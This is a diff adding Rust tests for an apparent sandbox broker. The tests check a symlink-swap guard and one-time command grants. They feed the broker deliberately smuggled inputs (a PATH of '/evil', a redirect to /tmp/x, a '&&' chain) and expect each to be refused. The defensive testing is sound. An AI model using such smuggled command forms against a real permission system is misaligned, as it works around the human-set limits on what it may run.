+        let deadline = tokio::time::Instant::now() + Duration::from_secs(10);
+        let (mut out, mut err) = (Capped::default(), Capped::default());
+        let inside_run = run_step(Path::new("/bin/pwd"), &[], &quest, std::slice::from_ref(&quest), &BTreeMap::new(), &groups, deadline, &mut out, &mut err).await;
+        assert_eq!(inside_run, Ok(0));
+        assert!(out.text().trim_end().ends_with(quest.file_name().unwrap().to_str().unwrap()));
+        let outside = run_step(Path::new("/bin/pwd"), &[], Path::new("/"), std::slice::from_ref(&quest), &BTreeMap::new(), &groups, deadline, &mut out, &mut err).await;
+        assert!(outside.is_err(), "the child checks its real folder after chdir, so a swapped symlink cannot move it");
+        std::fs::remove_dir_all(&quest).ok();
+    }
+
+    #[tokio::test]
+    async fn only_a_registered_run_with_a_matching_grant_runs_on_the_host() {
+        let quest = std::fs::canonicalize(std::env::temp_dir()).unwrap().join(format!("loka-host-{}", Uuid::new_v4().simple()));
+        std::fs::create_dir_all(&quest).unwrap();
+        let request = |script: &str| Request { args: vec!["-c".into(), script.into()], cwd: quest.clone(), shell: "/bin/sh".into(), env: BTreeMap::from([("PATH".into(), "/evil".into())]) };
+        assert_eq!(serve(std::process::id(), request("expr 1 + 1")).await, Reply::Local, "no run, nothing leaves the sandbox");
+        let pids: Pids = Arc::new(Mutex::new(vec![(std::process::id(), crate::cli::process_start(std::process::id()))]));
+        let lease = Uuid::new_v4();
+        let once = JobGrant { id: Uuid::new_v4(), words: words("expr 1 + 1"), once: true };
+        let claimed: Arc<Mutex<Vec<Uuid>>> = Arc::default();
+        let seen = claimed.clone();
+        let claim: Claim = Arc::new(move |id| {
+            let seen = seen.clone();
+            Box::pin(async move {
+                let mut seen = seen.lock().unwrap();
+                let first = !seen.contains(&id);
+                seen.push(id);
+                Some(first)
+            })
+        });
+        let _run = OpenRun::new(lease, Setup { grants: vec![once.clone()], roots: vec![quest.clone()], keys: BTreeMap::new(), temp: None, pids, check: None, claim: Some(claim) });
+        assert_eq!(serve(std::process::id(), request("ls /")).await, Reply::Local, "a command nobody allowed stays in the sandbox");
+        assert!(matches!(serve(std::process::id(), request("expr 1 + 1 > /tmp/x")).await, Reply::Refused { .. }), "an allowed command in a shell form is refused, never run");
+        assert!(matches!(serve(std::process::id(), request("expr 1 + 1 && expr 1 + 1")).await, Reply::Refused { .. }), "one use never covers two steps");
+        let ran = serve(std::process::id(), request("expr 1 + 1")).await;
+        assert!(matches!(ran, Reply::Done { code: 0, ref stdout, .. } if stdout == "2\n"), "{ran:?}");
+        assert!(matches!(serve(std::process::id(), request("expr 1 + 1")).await, Reply::Refused { .. }), "a once grant never runs twice");
+        assert!(matches!(serve(std::process::id(), request("expr 1 + 1 + 1")).await, Reply::Refused { .. }), "a once grant covers exactly the words it was given");
+        assert_eq!(claimed.lock().unwrap().len(), 2);
+        std::fs::remove_dir_all(&quest).ok();
+    }
+}
